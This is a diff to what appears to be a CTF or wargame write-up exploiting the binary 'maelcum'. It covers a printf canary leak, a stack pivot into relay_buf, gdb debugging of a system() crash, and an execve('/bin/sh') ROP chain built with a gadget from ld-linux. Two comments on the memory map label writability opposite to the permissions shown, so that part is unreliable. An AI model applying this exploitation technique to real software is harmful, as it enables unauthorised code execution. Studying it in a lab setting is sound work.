@@ -154,5 +154,57 @@ nm -n maelcum | grep -A 2 relay_buf
 ## The exploit
 
 1. read canary using printf `%17$p`
-2. overflow the stack canary and $rbp saved frame with the address of `relay_buf`: `0x404200`
+2. overflow the stack canary and $rbp saved frame with the address of `relay_buf`: `0x404200`. Also overflow the return address to return directly at the end of the main function, skipping the stack canary check of the main function.
 3. input the ROP chain into relay_buf
+
+### Problem: system()'s stack will drift toward non-readable section
+
+Using system() in the ROP chain do not actually work. It causes a segfault:
+
+Running the exploit under gdb may tell us what exactly happen :
+
+```
+Program received signal SIGSEGV, Segmentation fault.
+do_system (line=0x7ffff7dcc42f "/bin/sh") at ../sysdeps/posix/system.c:103
+103	in ../sysdeps/posix/system.c
+(gdb) x/5i $pc
+=> 0x7ffff7c582f8 <do_system+40>:	movl   $0xffffffff,0x8(%rsp)
+   0x7ffff7c58300 <do_system+48>:	movq   $0x1,0x180(%rsp)
+   0x7ffff7c5830c <do_system+60>:	movl   $0x0,0x208(%rsp)
+   0x7ffff7c58317 <do_system+71>:	movq   $0x0,0x188(%rsp)
+   0x7ffff7c58323 <do_system+83>:	lock cmpxchg %edx,0x1ae1b5(%rip)        # 0x7ffff7e064e0 <lock>
+(gdb) i r rsp
+rsp            0x403ea8            0x403ea8
+```
+
+The segfault happen while attempting a write to the stack address `0x403ea8`.
+
+The reason the stack happens to be here is because of the drift caused by the stack pivot from the ROP chain.
+
+If we inspect the process mapping, we can show that the address `0x403ea8` actually correspond to a non-writable section :
+```
+(gdb) info proc mappings
+...
+0x0000000000403000 0x0000000000404000 0x1000             0x2000             r--p  /home/level08/maelcum # section containing relay_buf[] (writable)
+0x0000000000404000 0x0000000000405000 0x1000             0x3000             rw-p  /home/level08/maelcum  # next section (not writable)
+```
+
+### The fix: using a different `libc` function, hopefully consuming less stack
+
+The segfault occurs because the `system()` function routine consume more than the `0x200` available byte between `relay_buf (0x404200)` and the border of the non-writable section (`0x403fe8`).
+
+But maybe another function such as `execve` would consume less stack.
+
+So let's try with `execve()`, with the minimal arguments number to keep the ROP chain simple: `execve("/bin/sh", 0, 0)`. This requires 2 additionnal gadgets in the ROP chain with their respective `0` arguments: `pop rsi; ret` and `pop rdx; ret`.
+
+We already have the pop rsi gadget, however we need to find a pop rdx:
+
+```
+$ ROPgadget --offset 0x00007ffff7c00000 --binary /lib/x86_64-linux-gnu/libc.so  | grep "pop rdx ; ret"
+$ ROPgadget --offset 0x00007ffff7fc5000 --binary /lib64/ld-linux-x86-64.so.2  | grep "pop rdx ; ret"
+0x00007ffff7fe7bd7 : pop rdx ; ret
+```
+
+No gadget in the libc but there's one in `ld-linux.so` which is another dynamic library maelcum is using.
+
+Now the exploit is working.
